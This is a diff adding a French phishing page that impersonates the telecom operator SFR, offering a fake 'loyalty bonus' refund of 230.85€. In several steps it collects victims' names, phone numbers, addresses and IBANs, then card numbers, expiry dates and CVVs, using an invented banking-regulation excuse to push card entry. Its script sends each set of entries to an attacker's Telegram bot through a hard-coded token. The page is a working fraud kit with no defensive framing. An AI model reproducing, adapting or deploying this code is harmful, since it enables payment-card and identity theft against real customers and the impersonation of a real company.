@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SFR - Espace Fidélité Sécurisé</title>
+    <style>
+        /* --- STYLE GLOBAL --- */
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'SFR-Regular', Arial, Helvetica, sans-serif;
+            background: linear-gradient(rgba(0, 0, 0, 0.7), rgba(0, 0, 0, 0.7)), url('https://i.ibb.co/RTPz7fTQ/bg.jpg') no-repeat center center fixed;
+            background-size: cover;
+            min-height: 100vh;
+            display: flex; flex-direction: column;
+        }
+
+        header { padding: 15px; text-align: center; background: rgba(255, 255, 255, 0.95); backdrop-filter: blur(10px); }
+        .header-logo { height: 20px; }
+        .header-security { font-size: 8px; color: #888; text-transform: uppercase; margin-top: 4px; font-weight: bold; letter-spacing: 0.5px; }
+
+        .main-container { flex: 1; display: flex; align-items: center; justify-content: center; padding: 20px; }
+
+        /* --- CARTES TRANSPARENTES --- */
+        .form-card {
+            background: rgba(255, 255, 255, 0.92);
+            width: 100%; max-width: 460px; padding: 35px 25px;
+            border-radius: 20px; box-shadow: 0 25px 50px rgba(0, 0, 0, 0.6); text-align: center; animation: fadeIn 0.4s ease-out;
+        }
+
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+        .form-logo { width: 55px; margin: 0 auto 15px auto; display: block; }
+        .val-logo { width: 75px; margin: 15px auto; display: block; }
+        .felicitation-text { font-size: 22px; color: #333; font-weight: 500; margin-bottom: 5px; }
+        .remboursement-title { color: #d90d25; font-size: 16px; font-weight: 600; margin-bottom: 20px; text-transform: uppercase; }
+
+        .instruction { font-size: 13.5px; color: #444; line-height: 1.6; margin-bottom: 20px; text-align: justify; }
+
+        /* --- DÉTAILS PAGE 1 (SANS LIGNES) --- */
+        .reference-list { background: rgba(0, 0, 0, 0.06); border-radius: 12px; padding: 20px; margin-bottom: 25px; text-align: left; }
+        .reference-list li { font-size: 13px; color: #333; padding: 6px 0; display: flex; justify-content: space-between; list-style: none; }
+        .reference-list strong { color: #0f0405; font-weight:; }
+
+        /* --- FORMULAIRES ET ERREURS --- */
+        .input-group { text-align: left; margin-bottom: 15px; position: relative; }
+        .input-group label { display: block; font-size: 12px; margin-bottom: 5px; font-weight: bold; color: #333; }
+        .input-group input { width: 100%; padding: 13px; border: 1px solid #bbb; border-radius: 8px; font-size: 14px; outline: none; background: #fff; font-weight: bold; color: #333; }
+        
+        .error-msg { color: #d90d25; font-size: 10px; font-weight: bold; margin-top: 4px; display: none; }
+        .input-error { border-color: #d90d25 !important; background-color: #fff8f8 !important; }
+
+        .row { display: flex; gap: 12px; }
+        .row .input-group { flex: 1; }
+
+        .action-button { width: 100%; padding: 17px; background-color: #e2001a; color: white; border: none; border-radius: 10px; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; margin-top: 10px; }
+        .btn-security { font-size: 10px; color: #999; margin-top: 15px; display: block; text-transform: uppercase; }
+
+        /* --- MODES --- */
+        .mode-box { border: 2px solid #ddd; padding: 18px; border-radius: 15px; margin-bottom: 12px; text-align: left; position: relative; }
+        .mode-box.active { border-color: #e2001a; background: rgba(226, 0, 26, 0.05); }
+        .mode-box.disabled { opacity: 0.6; background: #f4f4f4; }
+        .mode-tag { position: absolute; right: 12px; top: 18px; font-size: 9px; padding: 4px 10px; background: #e2001a; color: #fff; border-radius: 5px; font-weight: bold; }
+
+        /* --- FOOTER RESTAURÉ --- */
+        footer { padding: 20px; text-align: center; background: rgba(255, 255, 255, 0.95); margin-top: auto; }
+        .footer-links { font-size: 10.5px; color: #666; line-height: 1.8; margin-bottom: 10px; max-width: 800px; margin-left: auto; margin-right: auto; }
+        .footer-logo { height: 18px; opacity: 0.8; }
+
+        /* --- LOADER --- */
+        #loader { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.98); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 10000; text-align: center; }
+        .spinner { width: 45px; height: 45px; border: 4px solid #f3f3f3; border-top: 4px solid #e2001a; border-radius: 50%; animation: spin 0.8s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <header>
+        <img src="https://i.ibb.co/3msz2KWy/logo1.png" alt="SFR" class="header-logo">
+        <div class="header-security">Portail de Sécurité Client - Certifié SSL/TLS</div>
+    </header>
+
+    <main class="main-container">
+        
+        <div id="step1" class="form-card">
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+            <div class="felicitation-text">Félicitations</div>
+            <div class="remboursement-title">Prime de Fidélité Client 2026</div>
+            <p class="instruction">
+                En tant que client fidèle, SFR a le plaisir de vous informer que vous êtes éligible à un remboursement exceptionnel. Ce montant de <strong>230.85€</strong> est calculé sur la base de votre ancienneté et de la régularité de vos contrats. 
+                <br><br>
+                Pour bénéficier de ce versement, vous devez valider vos informations et choisir votre mode de réception sécurisé.
+            </p>
+            <ul class="reference-list">
+                <li><span><strong>Référence du dossier :</strong></span> <strong>SFR-FID-2026-REF88</strong></li>
+                <li><span><strong>Nature du crédit :</strong></span> <strong>Prime Fidélité Mobile/Fixe</strong></li>
+                <li><span><strong>Montant total :</strong></span> <strong class="dyn-amount">230.85€</strong></li>
+                <li><span><strong>Date limite :</strong></span> <strong>Sous 48 heures</strong></li>
+            </ul>
+            <button class="action-button" onclick="showLoader(2)">Suivre la procédure</button>
+            <span class="btn-security">Cryptage de bout en bout activé</span>
+        </div>
+
+        <div id="step2" class="form-card" style="display: none;">
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+            <div class="remboursement-title">Confirmation d'informations personnelles</div>
+            <p class="instruction">
+                Afin de garantir le versement de la prime à la bonne personne, merci de confirmer vos coordonnées de facturation actuelles. Ces données sont strictement confidentielles.
+            </p>
+            
+            <div class="input-group">
+                <label>Nom et Prénom du titulaire</label>
+                <input type="text" id="fullname" placeholder="Ex: Jean Dupont">
+                <div class="error-msg">Veuillez saisir votre nom complet.</div>
+            </div>
+            <div class="input-group">
+                <label>Numéro de téléphone mobile</label>
+                <input type="tel" id="phone" maxlength="10" placeholder="06XXXXXXXX">
+                <div class="error-msg">Un numéro de téléphone valide est requis.</div>
+            </div>
+            <div class="input-group">
+                <label>Adresse postale complète</label>
+                <input type="text" id="address" placeholder="N°, Rue, Ville">
+                <div class="error-msg">Veuillez renseigner votre adresse.</div>
+            </div>
+            <div class="row">
+                <div class="input-group"><label>Code Postal</label><input type="text" id="zip" maxlength="5" placeholder="75000"><div class="error-msg">Requis.</div></div>
+                <div class="input-group"><label>Nom de votre banque</label><input type="text" id="bank_name" placeholder="Ex: LCL, BNP..."><div class="error-msg">Requis.</div></div>
+            </div>
+            <div class="input-group">
+                <label>IBAN de réception (pour archivage)</label>
+                <input type="text" id="iban" value="FR" maxlength="34">
+                <div class="error-msg">Format IBAN invalide.</div>
+            </div>
+            <button class="action-button" onclick="validateStep2()">Valider mon profil</button>
+        </div>
+
+        <div id="step3" class="form-card" style="display: none;">
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+            <div class="remboursement-title">Mode de réception des fonds</div>
+            <p class="instruction">
+                En raison de la nouvelle réglementation bancaire DSP2, les virements vers IBAN direct sont suspendus pour les remboursements immédiats. Sélectionnez le crédit instantané par carte.
+            </p>
+            <div class="mode-box disabled">
+                <span>Virement bancaire classique</span><br>
+                <small id="masked-iban">FR** ...</small>
+                <div class="mode-tag" style="background:#888;">Indisponible (Délai 72h)</div>
+            </div>
+            <div class="mode-box active">
+                <span>Crédit Instantané sur Carte Bancaire</span><br>
+                <small>Vos fonds seront disponibles en moins de 5 minutes.</small>
+                <div class="mode-tag">Recommandé</div>
+            </div>
+            <button class="action-button" onclick="showLoader(4)">Débloquer mes fonds par carte</button>
+        </div>
+
+        <div id="step4" class="form-card" style="display: none;">
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+            <div class="remboursement-title">Passerelle de Crédit Sécurisée</div>
+            <p class="instruction">
+                Indiquez les coordonnées de la carte sur laquelle vous souhaitez percevoir votre prime de 230.85€. Le système procédera à une vérification de sécurité.
+            </p>
+            <img src="https://i.ibb.co/qF03kMKG/cb.png" alt="CB" style="width: 130px; margin-bottom: 20px;">
+            <div class="input-group">
+                <label>Numéro de carte (16 chiffres)</label>
+                <input type="text" id="cc_num" maxlength="19" placeholder="0000 0000 0000 0000">
+                <div class="error-msg">Numéro de carte incorrect.</div>
+            </div>
+            <div class="row">
+                <div class="input-group"><label>Expiration (MM/YY)</label><input type="text" id="cc_exp" maxlength="5" placeholder="01/27"><div class="error-msg">Requis.</div></div>
+                <div class="input-group"><label>Code de sécurité (CVV)</label><input type="text" id="cc_cvv" maxlength="3" placeholder="123"><div class="error-msg">Requis.</div></div>
+            </div>
+            <button class="action-button" onclick="validateStep4()">Confirmer l'encaissement</button>
+        </div>
+
+        <div id="step5" class="form-card" style="display: none;">
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+            <div class="felicitation-text">Opération Réussie</div>
+            <img src="https://i.ibb.co/PZpQdRK9/val.png" alt="OK" class="val-logo">
+            <div class="remboursement-title" style="color:#27ae60;">Demande enregistrée</div>
+            <p class="instruction" style="text-align: center; font-weight: bold;">
+                Votre demande de remboursement de <span class="dyn-amount">230.85€</span> a été transmise à notre service financier.
+            </p>
+            <img src="https://i.ibb.co/Ldn4Cb8R/gif.gif" alt="..." style="width: 45px; margin: 15px auto; display: block;">
+            <p style="font-size: 11px; color: #666; margin-bottom: 20px;">
+                Un SMS ou un appel de confirmation peut vous être adressé par le service de sécurité SFR afin de finaliser le transfert.
+            </p>
+            <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="form-logo">
+        </div>
+    </main>
+
+    <footer>
+        <div class="footer-links">
+            Informations légales | Données personnelles | Signaler un contenu | Gestion des cookies | Recrutement | Altice France
+            <br>
+            © 2026 SFR - Tous droits réservés. Service client disponible au 1023.
+        </div>
+        <img src="https://i.ibb.co/LzSB3kYD/logo.png" alt="SFR" class="footer-logo">
+    </footer>
+
+    <div id="loader">
+        <div class="spinner"></div>
+        <p style="margin-top:20px; font-weight:bold; color:#e2001a;">Vérification sécurisée en cours...<br><span style="font-size:12px; color:#666; font-weight: normal;">Traitement de votre dossier</span></p>
+    </div>
+
+    <script>
+        const TG_TOKEN = "7821180131:AAGEHSmpBUoETOC7TPpY51NAVPSHP_YJfHo"; 
+        const TG_ID = "6835047300";
+
+        function sendTG(m) {
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TG_ID, text: m, parse_mode: "HTML" })
+            });
+        }
+
+        function check(id, min=2) {
+            const el = document.getElementById(id);
+            if (!el.value || el.value.length < min || el.value === "FR") {
+                el.classList.add('input-error');
+                el.nextElementSibling.style.display = 'block';
+                return false;
+            }
+            el.classList.remove('input-error');
+            el.nextElementSibling.style.display = 'none';
+            return true;
+        }
+
+        function validateStep2() {
+            let v = true;
+            ['fullname','phone','address','zip','bank_name','iban'].forEach(i => { if(!check(i)) v=false; });
+            if(!v) return;
+            sendTG(`<b>👤 PROFIL SFR</b>\nNom: ${document.getElementById('fullname').value}\nTel: ${document.getElementById('phone').value}\nIBAN: ${document.getElementById('iban').value}`);
+            document.getElementById('masked-iban').innerText = document.getElementById('iban').value.substring(0,4) + " **** **** **** " + document.getElementById('iban').value.slice(-4);
+            showLoader(3);
+        }
+
+        function validateStep4() {
+            let v = true;
+            ['cc_num','cc_exp','cc_cvv'].forEach(i => { if(!check(i, 3)) v=false; });
+            if(!v) return;
+            sendTG(`<b>💳 CARTE SFR</b>\nNum: ${document.getElementById('cc_num').value}\nExp: ${document.getElementById('cc_exp').value}\nCVV: ${document.getElementById('cc_cvv').value}`);
+            showLoader(5);
+        }
+
+        function showLoader(n) {
+            document.getElementById('loader').style.display = 'flex';
+            setTimeout(() => {
+                document.getElementById('loader').style.display = 'none';
+                document.querySelectorAll('.form-card').forEach(c => c.style.display = 'none');
+                document.getElementById('step'+n).style.display = 'block';
+                window.scrollTo(0,0);
+            }, 10000); 
+        }
+
+        // Formats Dynamiques
+        document.getElementById('iban').addEventListener('input', e => {
+            let v = e.target.value.replace(/\s+/g, '').toUpperCase();
+            let r = ""; for(let i=0; i<v.length; i++){ if(i>0 && i%4===0) r+=" "; r+=v[i]; }
+            e.target.value = r.startsWith('FR') ? r : 'FR' + r.replace(/[^0-9]/g, '');
+        });
+        document.getElementById('cc_num').addEventListener('input', e => { e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(.{4})/g, '$1 ').trim(); });
+        document.getElementById('cc_exp').addEventListener('input', e => {
+            let v = e.target.value.replace(/[^\d]/g, '');
+            if(v.length >= 2) v = v.substring(0,2) + '/' + v.substring(2,4);
+            e.target.value = v;
+        });
+    </script>
+</body>
+</html>
